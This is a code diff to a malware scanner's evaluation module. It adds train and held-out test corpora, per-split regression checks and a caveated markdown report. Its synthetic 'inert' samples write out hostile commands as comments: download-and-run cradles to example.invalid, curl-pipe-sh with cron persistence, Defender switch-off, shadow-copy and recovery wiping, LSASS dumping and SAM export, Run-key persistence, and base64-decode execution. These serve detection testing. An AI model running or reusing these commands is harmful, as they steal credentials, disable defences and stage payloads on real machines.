@@ -45,6 +45,7 @@ from sentinel.config import Config
 from sentinel.scanner.checks import EICAR, Allowlist, gate_score
 
 MALICIOUS, CLEAN = "malicious", "clean"
+TRAIN, TEST = "train", "test"  # TEST: evaluation_heldout.py, never used while changing detection logic
 BASELINE_PATH = Path(__file__).parent / "data" / "eval_baseline.json"
 TIERS = ("high", "suspicious", "informational")
 
@@ -213,6 +214,85 @@ def corpus(seed: int = 3141) -> list[Sample]:
         Sample("clean/eicar_partial.txt", CLEAN, "lookalike", "first half of the EICAR string only", None,
                EICAR[:34]),
     ]
+
+    # ---- Phase 3B additions to TRAIN (seen while changing logic) ----------------------------
+    sched = j("Register-", "Scheduled", "Task")
+    iwr = j("Invoke-", "Web", "Request")
+    mp_set = j("Set-", "Mp", "Preference")
+    mp_add = j("Add-", "Mp", "Preference")
+    bcd = j("bcd", "edit")
+    coms = j("coms", "vcs.dll")
+    b64s = j("From", "Base64", "String")
+    runkey = j("Software\\Microsoft\\Windows\\Current", "Version\\Run")
+    shx = j("Shell", "Execute")
+
+    def rem(lines: list[str], mark: str = "REM") -> bytes:
+        return ("\n".join([f"{mark} {INERT.decode()[2:].strip()}"] + [f"{mark} {x}" for x in lines]) + "\n").encode()
+
+    m += [
+        # No YARA expectation: the starter cradle rule needs the word "powershell", which a .ps1 need not contain.
+        Sample("train/persist.ps1", MALICIOUS, "dropper", "inert download-execute plus scheduled-task persistence",
+               None, rem([f"{iex} ({iwr} http://example.invalid/p.ps1).Content",
+                                  f"{sched} -TaskName Updater -Action $a -Trigger $t"], "#")),
+        Sample("train/stager.sh", MALICIOUS, "dropper", "inert shell stager: curl | sh plus cron persistence", None,
+               rem(["curl -fsSL http://example.invalid/i.sh | sh",
+                    "(crontab -l; echo '@reboot /tmp/.x') | crontab -"], "#")),
+        Sample("train/defender_off.ps1", MALICIOUS, "evasion", "inert Defender switch-off and exclusion", None,
+               rem([f"{mp_set} -DisableRealtimeMonitoring $true", f"{mp_add} -ExclusionPath C:\\Users\\Public"],
+                   "#")),
+        Sample("train/ransom_prep.cmd", MALICIOUS, "dropper", "inert ransomware preparation (backups, recovery)",
+               "suspicious", rem([f"{vss} /all /quiet", f"{bcd} /set {{default}} recoveryenabled No"])),
+        Sample("train/lsass.bat", MALICIOUS, "credential", "inert LSASS dump and SAM export", None,
+               rem([f"rundll32 {coms}, MiniDump 624 C:\\t\\l.dmp full", "reg save HKLM\\SAM C:\\t\\s"])),
+        Sample("train/runkey.vbs", MALICIOUS, "dropper", "inert WSH dropper with Run-key persistence", "suspicious",
+               INERT + f"' Set s = CreateObject(\"{wsh}\")\n' Set h = CreateObject(\"{xhr}\")\n"
+                       f"' s.RegWrite \"HKCU\\{runkey}\\u\", \"x\"\n' s{run}\"x\")\n".encode()),
+        Sample("train/invoice.tar.gz", MALICIOUS, "archive", "tar.gz holding the inert PowerShell cradle", None,
+               _gz(_tar({"invoice/open.ps1": cradle}))),
+        Sample("train/nested.zip", MALICIOUS, "archive", "zip in a zip holding the inert .js dropper", None,
+               _zip({"inner.zip": _zip({"doc.js": dropper_js})})),
+        Sample("train/report.pdf.hta", MALICIOUS, "disguise", "disguised HTA that fetches and runs a payload", None,
+               f"<!-- {INERT.decode().strip()} -->\n<script>/* var h = new ActiveXObject('{xhr}');\n"
+               f"new ActiveXObject('Shell.Application').{shx}('p.exe'); */</script>\n".encode()),
+        Sample("train/b64.ps1", MALICIOUS, "dropper", "inert base64-decode-and-run", None,
+               rem([f"{iex} ([Text.Encoding]::UTF8.GetString([Convert]::{b64s}($p)))"], "#")),
+    ]
+    c += [
+        Sample("train/clean/backup_task.bat", CLEAN, "lookalike", "admin script creating a nightly backup task",
+               None, b"@echo off\nschtasks /create /tn NightlyBackup /tr C:\\backup\\run.cmd /sc daily /st 01:00\n"),
+        Sample("train/clean/enable_web.sh", CLEAN, "lookalike", "enables a web server service", None,
+               b"#!/bin/sh\nset -e\napt-get install -y nginx\nsystemctl enable nginx\n", 0o755),
+        Sample("train/clean/get_tool.sh", CLEAN, "lookalike", "vendor installer one-liner (curl | sh)", None,
+               b"#!/bin/sh\ncurl --proto '=https' -sSf https://example.com/install.sh | sh\n", 0o755),
+        Sample("train/clean/quickscan.ps1", CLEAN, "lookalike", "starts a Defender quick scan", None,
+               b"Start-MpScan -ScanType QuickScan\nGet-MpComputerStatus | Select AMRunningMode\n"),
+        Sample("train/clean/shadows.ps1", CLEAN, "lookalike", "lists shadow copies", None,
+               f"Get-CimInstance {j('Win32_', 'Shadow', 'Copy')} | Select-Object ID, InstallDate\n".encode()),
+        Sample("train/clean/encode.ps1", CLEAN, "lookalike", "encodes a string to base64 (no execution)", None,
+               b"$b = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes('report'))\nWrite-Output $b\n"),
+        Sample("train/clean/api.js", CLEAN, "lookalike", "web page script that fetches JSON", None,
+               b"fetch('https://api.example.com/items').then(r => r.json()).then(show);\n"),
+        Sample("train/clean/parse.js", CLEAN, "lookalike", "regular expressions with exec()", None,
+               b"const re = /(\\d+)-(\\d+)/g; let m; while ((m = re.exec(s)) !== null) { out.push(m[1]); }\n"),
+        Sample("train/clean/crontab_list.sh", CLEAN, "lookalike", "prints the crontab", None,
+               b"#!/bin/sh\ncrontab -l\n", 0o755),
+        Sample("train/clean/rotate.ps1", CLEAN, "lookalike", "deletes old backup files (not shadow copies)", None,
+               b"Get-ChildItem D:\\Backups -Filter *.bak | Where-Object LastWriteTime -lt (Get-Date).AddDays(-30) |"
+               b" Remove-Item\n"),
+        Sample("train/clean/docs.zip", CLEAN, "lookalike", "zip of markdown notes", None,
+               _zip({"notes/a.md": b"# Notes\n" * 40, "notes/b.md": b"- item\n" * 60})),
+        Sample("train/clean/tools.tar.gz", CLEAN, "lookalike", "tar.gz holding an ordinary build script", None,
+               _gz(_tar({"tools/build.sh": b"#!/bin/sh\nmake\n"}))),
+        Sample("train/clean/index.html", CLEAN, "lookalike", "web page with a script tag", None,
+               b"<html><body><script>document.title = 'Hi';</script></body></html>\n"),
+        Sample("train/clean/settings.json", CLEAN, "lookalike", "config with a base64 value", None,
+               ('{"logo": "' + "".join(rnd.choice("ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789+/") for _ in range(300))
+                + '"}\n').encode()),
+        Sample("train/clean/setup.cmd", CLEAN, "lookalike", "silent MSI install", None,
+               b"@echo off\nmsiexec /i C:\\Installers\\app.msi /qn /norestart\n"),
+        Sample("train/clean/profile.ps1", CLEAN, "lookalike", "PowerShell profile with aliases", None,
+               b"Set-Alias ll Get-ChildItem\nfunction prompt { \"PS $(Get-Location)> \" }\n"),
+    ]
     return m + c
 
 
@@ -235,16 +315,7 @@ def _eval_config(cfg: Config) -> Config:
     return c
 
 
-def run(cfg: Config, workdir: Path, seed: int = 3141) -> dict[str, Any]:
-    from sentinel.core import build_scanner
-
-    samples = corpus(seed)
-    root = workdir / "corpus"
-    write_corpus(root, samples)
-    ecfg = _eval_config(cfg)
-    sc = build_scanner(ecfg, use_cache=False, workers=1)
-    sc.allowlist = Allowlist()
-    threshold = ecfg.quarantine.threshold
+def _score(sc: Any, root: Path, samples: list[Sample], threshold: int) -> list[Outcome]:
     by_path = {os.path.normcase(str(Path(r.path).resolve())): r for r in sc.scan(root)}
     outcomes: list[Outcome] = []
     for s in samples:
@@ -257,24 +328,42 @@ def run(cfg: Config, workdir: Path, seed: int = 3141) -> dict[str, Any]:
                         if "yara:" in f.check and (f.info or {}).get("tier")})
         outcomes.append(Outcome(
             s.name, s.label, s.category, s.description, r.score, r.score >= threshold, r.score > 0,
-            sorted({f.check for f in r.findings}), tiers, s.expect_tier,
+            sorted({f.check for f in r.findings if f.points > 0 or "yara:" in f.check}), tiers, s.expect_tier,
             (s.expect_tier in tiers) if s.expect_tier else None, r.error or r.skipped,
             "" if r.score >= threshold else (gate_score(r.findings, threshold)[1]
                                              or f"score {r.score} is below the threshold {threshold}")))
+    return outcomes
+
+
+def run(cfg: Config, workdir: Path, seed: int = 3141, heldout_seed: int = 2718) -> dict[str, Any]:
+    """Scan the TRAIN corpus and the held-out TEST corpus; report each separately."""
+    from sentinel.core import build_scanner
+    from sentinel.evaluation_heldout import heldout
+
+    ecfg = _eval_config(cfg)
+    sc = build_scanner(ecfg, use_cache=False, workers=1)
+    sc.allowlist = Allowlist()
+    threshold = ecfg.quarantine.threshold
+    out: dict[str, Any] = {}
+    for split, samples in ((TRAIN, corpus(seed)), (TEST, heldout(heldout_seed))):
+        root = workdir / split
+        write_corpus(root, samples)
+        out[split] = summarise(_score(sc, root, samples, threshold))
     yara = getattr(sc, "yara_status", None)
-    return summarise(outcomes, threshold, {
-        "seed": seed, "threshold": threshold, "platform": platform.platform(), "python": sys.version.split()[0],
-        "yara_active": bool(yara and getattr(yara, "active", False)),
+    out["meta"] = {
+        "seed": seed, "heldout_seed": heldout_seed, "threshold": threshold, "platform": platform.platform(),
+        "python": sys.version.split()[0], "yara_active": bool(yara and getattr(yara, "active", False)),
         "community_ruleset": bool(cfg.rules.use_active_ruleset and (cfg.rulesets_dir / "active").exists()),
         "generated_at": time.strftime("%Y-%m-%dT%H:%M:%SZ", time.gmtime()),
-    })
+    }
+    return out
 
 
 def _rate(n: int, d: int) -> float | None:
     return round(100.0 * n / d, 1) if d else None
 
 
-def summarise(outcomes: list[Outcome], threshold: int, meta: dict[str, Any]) -> dict[str, Any]:
+def summarise(outcomes: list[Outcome]) -> dict[str, Any]:
     mal = [o for o in outcomes if o.label == MALICIOUS]
     cln = [o for o in outcomes if o.label == CLEAN]
     cats: dict[str, dict[str, Any]] = {}
@@ -290,7 +379,6 @@ def summarise(outcomes: list[Outcome], threshold: int, meta: dict[str, Any]) -> 
                     "fired_on_clean": sum(t in o.tiers for o in cln),
                     "expected": len(exp), "expected_and_fired": sum(bool(o.tier_hit) for o in exp)}
     return {
-        "meta": meta,
         "malicious": {"samples": len(mal), "detected": sum(o.quarantine for o in mal),
                       "flagged": sum(o.flagged for o in mal),
                       "detection_rate": _rate(sum(o.quarantine for o in mal), len(mal)),
@@ -306,38 +394,62 @@ def summarise(outcomes: list[Outcome], threshold: int, meta: dict[str, Any]) -> 
 
 
 # ---- regression baseline ---------------------------------------------------------------------
-def compare(result: dict[str, Any], baseline: dict[str, Any]) -> list[str]:
-    """Regressions against the committed baseline (empty list: no regression)."""
+def _compare_split(name: str, res: dict[str, Any], base: dict[str, Any]) -> list[str]:
     out = []
-    if result["malicious"]["detected"] < baseline["malicious_detected"]:
-        out.append(f"detection fell: {result['malicious']['detected']} of {result['malicious']['samples']} "
-                   f"(baseline {baseline['malicious_detected']})")
-    if result["clean"]["false_positives"] > baseline["clean_false_positives"]:
-        out.append(f"false positives rose: {result['clean']['false_positives']} of {result['clean']['samples']} "
-                   f"(baseline {baseline['clean_false_positives']})")
-    if result["clean"]["flagged"] > baseline["clean_flagged"]:
-        out.append(f"clean files flagged rose: {result['clean']['flagged']} (baseline {baseline['clean_flagged']})")
-    missed_now = {s["name"] for s in result["samples"] if s["label"] == MALICIOUS and not s["quarantine"]}
-    newly = sorted(missed_now - set(baseline.get("missed", [])))
+    m, c = res["malicious"], res["clean"]
+    if (m["detection_rate"] or 0) < (base["detection_rate"] or 0) or m["detected"] < base["malicious_detected"]:
+        out.append(f"{name}: detection fell: {m['detected']} of {m['samples']} ({m['detection_rate']}%; "
+                   f"baseline {base['malicious_detected']} of {base['malicious_samples']}, {base['detection_rate']}%)")
+    if (c["fp_rate"] or 0) > (base["fp_rate"] or 0) or c["false_positives"] > base["clean_false_positives"]:
+        out.append(f"{name}: false positives rose: {c['false_positives']} of {c['samples']} ({c['fp_rate']}%; "
+                   f"baseline {base['clean_false_positives']}, {base['fp_rate']}%)")
+    if c["flagged"] > base["clean_flagged"]:
+        out.append(f"{name}: clean files flagged rose: {c['flagged']} (baseline {base['clean_flagged']})")
+    missed_now = {s["name"] for s in res["samples"] if s["label"] == MALICIOUS and not s["quarantine"]}
+    newly = sorted(missed_now - set(base.get("missed", [])))
     if newly:
-        out.append("newly missed: " + ", ".join(newly))
-    fp_now = {s["name"] for s in result["samples"] if s["label"] == CLEAN and s["quarantine"]}
-    new_fp = sorted(fp_now - set(baseline.get("false_positives", [])))
+        out.append(f"{name}: newly missed: " + ", ".join(newly))
+    fp_now = {s["name"] for s in res["samples"] if s["label"] == CLEAN and s["quarantine"]}
+    new_fp = sorted(fp_now - set(base.get("false_positives", [])))
     if new_fp:
-        out.append("new false positives: " + ", ".join(new_fp))
+        out.append(f"{name}: new false positives: " + ", ".join(new_fp))
     return out
+
+
+def compare(result: dict[str, Any], baseline: dict[str, Any]) -> list[str]:
+    """Regressions against the committed baseline, per split (empty list: no regression).
+
+    Fails when held-out (TEST) detection falls, when either split's clean false-positive rate
+    rises, and on TRAIN regressions too (a newly missed or newly mis-quarantined sample)."""
+    out = []
+    for split in (TRAIN, TEST):
+        if split not in baseline:
+            out.append(f"baseline has no '{split}' section: regenerate it with sentinel eval --write-baseline")
+            continue
+        out += _compare_split(split.upper(), result[split], baseline[split])
+    return out
+
+
+def _baseline_split(res: dict[str, Any]) -> dict[str, Any]:
+    return {
+        "malicious_samples": res["malicious"]["samples"],
+        "malicious_detected": res["malicious"]["detected"],
+        "detection_rate": res["malicious"]["detection_rate"],
+        "clean_samples": res["clean"]["samples"],
+        "clean_false_positives": res["clean"]["false_positives"],
+        "fp_rate": res["clean"]["fp_rate"],
+        "clean_flagged": res["clean"]["flagged"],
+        "missed": sorted(s["name"] for s in res["samples"] if s["label"] == MALICIOUS and not s["quarantine"]),
+        "false_positives": sorted(s["name"] for s in res["samples"] if s["label"] == CLEAN and s["quarantine"]),
+    }
 
 
 def baseline_from(result: dict[str, Any]) -> dict[str, Any]:
     return {
-        "note": "Synthetic corpus only (sentinel eval). Starter rules, no community ruleset. Not a real-world rate.",
-        "malicious_samples": result["malicious"]["samples"],
-        "malicious_detected": result["malicious"]["detected"],
-        "clean_samples": result["clean"]["samples"],
-        "clean_false_positives": result["clean"]["false_positives"],
-        "clean_flagged": result["clean"]["flagged"],
-        "missed": sorted(s["name"] for s in result["samples"] if s["label"] == MALICIOUS and not s["quarantine"]),
-        "false_positives": sorted(s["name"] for s in result["samples"] if s["label"] == CLEAN and s["quarantine"]),
+        "note": "Synthetic corpus only (sentinel eval). Starter rules, no community ruleset. Not a real-world rate. "
+                "TEST is the held-out set (sentinel/evaluation_heldout.py).",
+        TRAIN: _baseline_split(result[TRAIN]),
+        TEST: _baseline_split(result[TEST]),
     }
 
 
@@ -358,6 +470,8 @@ LIMITS = """\
   here means the scanner, archive handling, YARA tiers and scoring work end to end, nothing more.
 - Real threats are packed, obfuscated, new, and written to avoid exactly these patterns. Sentinel's real
   detection rate on them is unknown and is certainly lower than the number above.
+- "Held out" means the TEST files were not looked at while the logic changed. They were still written by the
+  same person, who knew what the scanner looks for. A truly independent test needs samples from someone else.
 - The clean corpus is small and hand-made (lookalikes that share one trait with a threat). Its
   false-positive rate is a regression signal, not a field false-positive rate. The FP gate for the
   community ruleset (DETECTION_REPORT.md) runs over thousands of real clean system files and is the
@@ -371,83 +485,106 @@ LIMITS = """\
 """
 
 
+def _pct(v: float | None) -> str:
+    return "n/a" if v is None else f"{v:.1f}%"
+
+
+def _split_section(title: str, res: dict[str, Any]) -> list[str]:
+    m, c = res["malicious"], res["clean"]
+    lines = [
+        f"## {title}", "",
+        "| | Samples | Would be quarantined | Flagged (score > 0) |",
+        "|---|---|---|---|",
+        f"| Synthetic threats | {m['samples']} | {m['detected']} ({_pct(m['detection_rate'])}) | "
+        f"{m['flagged']} ({_pct(m['flag_rate'])}) |",
+        f"| Clean lookalikes | {c['samples']} | {c['false_positives']} ({_pct(c['fp_rate'])}) | "
+        f"{c['flagged']} ({_pct(c['flag_rate'])}) |",
+        "", "| Kind of synthetic threat | Samples | Would be quarantined | Flagged |", "|---|---|---|---|",
+    ]
+    for k, v in sorted(res["by_category"].items()):
+        lines.append(f"| {k} | {v['samples']} | {v['detected']} | {v['flagged']} |")
+    lines += ["", "| Rule tier | Fired on threats | Fired on clean files | Expected to fire | Expected and fired |",
+              "|---|---|---|---|---|"]
+    for t, v in res["by_tier"].items():
+        lines.append(f"| {t} | {v['fired_on_malicious']} | {v['fired_on_clean']} | {v['expected']} | "
+                     f"{v['expected_and_fired']} |")
+    lines += ["", "<details><summary>Every sample</summary>", "",
+              "| Sample | Label | What it is | Score | Result | Signals |", "|---|---|---|---|---|---|"]
+    for x in res["samples"]:
+        if x["label"] == MALICIOUS:
+            r = "detected" if x["quarantine"] else ("flagged only" if x["flagged"] else "**missed**")
+        else:
+            r = "**false positive**" if x["quarantine"] else ("flagged" if x["flagged"] else "clean")
+        name = x["name"].replace("|", "\\|")
+        lines.append(f"| `{name}` | {x['label']} | {x['description']} | {x['score']} | {r} | "
+                     f"{', '.join(x['checks']) or '-'} |")
+    lines += ["", "</details>", ""]
+    missed = [x for x in res["samples"] if x["label"] == MALICIOUS and not x["quarantine"]]
+    if missed:
+        lines += ["Not quarantined:", ""]
+        lines += [f"- `{x['name']}` (score {x['score']}): {x.get('why') or 'below the threshold'}" for x in missed]
+        lines.append("")
+    fps = [x for x in res["samples"] if x["label"] == CLEAN and x["quarantine"]]
+    if fps:
+        lines += ["False positives (clean files that would be quarantined):", ""]
+        lines += [f"- `{x['name']}` (score {x['score']}): {x['description']}; signals {', '.join(x['checks'])}"
+                  for x in fps]
+        lines.append("")
+    return lines
+
+
 def render_markdown(result: dict[str, Any]) -> str:
-    m, c, meta = result["malicious"], result["clean"], result["meta"]
-
-    def pct(v: float | None) -> str:
-        return "n/a" if v is None else f"{v:.1f}%"
-
+    meta, tr, te = result["meta"], result[TRAIN], result[TEST]
     lines = [
         "# Gleyde Sentinel: synthetic detection evaluation",
         "",
-        "> **Synthetic material only. Not a real-world malware catch rate.** Read the limits below before "
-        "quoting any number from this page.",
+        "> **Synthetic material only. NOT a real-world malware catch rate.** Nothing here is malware: every "
+        "\"threat\" is a harmless file written by the same people who wrote the detection logic. Read the "
+        "limits below before quoting any number from this page.",
         "",
         f"Generated {meta['generated_at']} by `sentinel eval` on {meta['platform']}, Python {meta['python']}. "
-        f"Corpus seed {meta['seed']}, quarantine threshold {meta['threshold']}. YARA "
+        f"Quarantine threshold {meta['threshold']}. YARA "
         f"{'active' if meta['yara_active'] else 'NOT active (YARA checks did not run)'}; community ruleset "
         f"{'used' if meta['community_ruleset'] else 'not used (starter rules only)'}.",
         "",
-        "## Result",
+        "## Summary",
         "",
-        "| | Samples | Would be quarantined | Flagged (score > 0) |",
+        "| Set | Threats quarantined | Clean files quarantined (false positives) | Clean files flagged |",
         "|---|---|---|---|",
-        f"| Synthetic threats | {m['samples']} | {m['detected']} ({pct(m['detection_rate'])}) | "
-        f"{m['flagged']} ({pct(m['flag_rate'])}) |",
-        f"| Clean lookalikes | {c['samples']} | {c['false_positives']} ({pct(c['fp_rate'])}) | "
-        f"{c['flagged']} ({pct(c['flag_rate'])}) |",
+        f"| **TEST (held out)** | {te['malicious']['detected']} / {te['malicious']['samples']} "
+        f"({_pct(te['malicious']['detection_rate'])}) | {te['clean']['false_positives']} / {te['clean']['samples']} "
+        f"({_pct(te['clean']['fp_rate'])}) | {te['clean']['flagged']} |",
+        f"| TRAIN | {tr['malicious']['detected']} / {tr['malicious']['samples']} "
+        f"({_pct(tr['malicious']['detection_rate'])}) | {tr['clean']['false_positives']} / {tr['clean']['samples']} "
+        f"({_pct(tr['clean']['fp_rate'])}) | {tr['clean']['flagged']} |",
         "",
-        "### By kind of synthetic threat",
+        "**TEST is the number to quote, with the caveats below.** TRAIN is the set the detection logic was "
+        "developed against, so it flatters the logic by construction.",
         "",
-        "| Kind | Samples | Would be quarantined | Flagged |",
-        "|---|---|---|---|",
     ]
-    for k, v in sorted(result["by_category"].items()):
-        lines.append(f"| {k} | {v['samples']} | {v['detected']} | {v['flagged']} |")
-    lines += ["", "### By rule tier", "",
-              "| Tier | Fired on threats | Fired on clean files | Expected to fire | Expected and fired |",
-              "|---|---|---|---|---|"]
-    for t, v in result["by_tier"].items():
-        lines.append(f"| {t} | {v['fired_on_malicious']} | {v['fired_on_clean']} | {v['expected']} | "
-                     f"{v['expected_and_fired']} |")
-    lines += ["", "### Every sample", "", "| Sample | Label | What it is | Score | Result | Signals |",
-              "|---|---|---|---|---|---|"]
-    for s in result["samples"]:
-        if s["label"] == MALICIOUS:
-            res = "detected" if s["quarantine"] else ("flagged only" if s["flagged"] else "**missed**")
-        else:
-            res = "**false positive**" if s["quarantine"] else ("flagged" if s["flagged"] else "clean")
-        sig = ", ".join(s["checks"]) or "-"
-        name = s["name"].replace("|", "\\|")
-        lines.append(f"| `{name}` | {s['label']} | {s['description']} | {s['score']} | {res} | {sig} |")
-    lines += ["", "## Method", "",
-              "1. `sentinel/evaluation.py` generates the corpus from a fixed seed (same bytes every run): "
-              "EICAR delivered the ways AMTSO feature-settings checks use (plain, renamed, padded, zip, nested "
-              "zip, gzip, tar); inert scripts that contain known dropper text (WSH dropper, PowerShell cradle "
-              "and encoded command, shadow-copy wiping, credential-tool commands) as comments; disguised names; "
-              "executable headers with random (packed-looking) bodies; and clean lookalikes.",
-              "2. The corpus is written to a temporary folder and scanned once by the scanner `sentinel scan` "
-              "builds (same checks, rules and threshold), with the scan cache off and an empty allowlist.",
-              "3. Each sample's label was fixed when it was written. A threat counts as detected if its score "
-              "reaches the quarantine threshold; a clean file counts as a false positive if it does.",
-              "4. `tests/test_eval.py` fails if detection falls or false positives rise against "
-              "`sentinel/data/eval_baseline.json` (starter rules, no community ruleset).",
-              "",
-              "AMTSO note: the AMTSO feature-settings checks are web pages that deliver EICAR in different ways; "
-              "the samples above reproduce the file-based ones offline. AMTSO's separate potentially-unwanted-"
-              "application test file was not included: its exact content could not be verified offline, and a "
-              "guessed copy would measure nothing.",
-              ""]
-    missed = [x for x in result["samples"] if x["label"] == MALICIOUS and not x["quarantine"]]
-    if missed:
-        lines += ["## Why the misses were missed", "",
-                  "By design, a suspicious-tier rule is worth 40-50 points: enough to flag and report a file, not to "
-                  "quarantine it alone. A file reaches the threshold when several signals add up, and a score built "
-                  "from one kind of signal only is capped just below it; a decisive signal (EICAR, a blocklisted "
-                  "hash, a high-tier rule) is enough alone. Packed-looking executables score entropy plus recent "
-                  "change only. These samples stopped short:", ""]
-        for x in missed:
-            lines.append(f"- `{x['name']}` (score {x['score']}): {x.get('why') or 'below the threshold'}")
-        lines.append("")
-    lines += [LIMITS]
+    lines += _split_section("TEST: held-out set (sentinel/evaluation_heldout.py)", te)
+    lines += _split_section("TRAIN: development set (sentinel/evaluation.py)", tr)
+    lines += [
+        "## Method", "",
+        "1. Two corpora are generated from fixed seeds (same bytes every run) and written to a temporary folder:",
+        "   * **TRAIN** (`corpus()` in `sentinel/evaluation.py`): EICAR delivered the ways AMTSO feature-settings "
+        "checks use, inert scripts with dropper text, disguised names, packed-looking executables, Phase 3B "
+        "behaviour samples, and clean lookalikes. The Phase 3B logic changes were made while looking at it.",
+        "   * **TEST** (`heldout()` in `sentinel/evaluation_heldout.py`): written after the Phase 3B logic was "
+        "frozen and run once. It uses different commands for the same behaviours, different obfuscation, "
+        "languages and wrappers, and different clean lookalikes. The logic was not changed after seeing its "
+        "result.",
+        "2. Each corpus is scanned once by the scanner `sentinel scan` builds (same checks, rules and threshold), "
+        "with the scan cache off and an empty allowlist.",
+        "3. A threat counts as detected if its score reaches the quarantine threshold; a clean file counts as a "
+        "false positive if it does.",
+        "4. `tests/test_eval.py` fails if the held-out detection rate falls or either clean false-positive rate "
+        "rises against `sentinel/data/eval_baseline.json`.",
+        "",
+        "AMTSO note: the AMTSO feature-settings checks are web pages that deliver EICAR in different ways; the "
+        "samples reproduce the file-based ones offline. AMTSO's potentially-unwanted-application test file was "
+        "not included: its exact content could not be verified offline.",
+        "",
+        LIMITS,
+    ]
     return "\n".join(lines) + "\n"
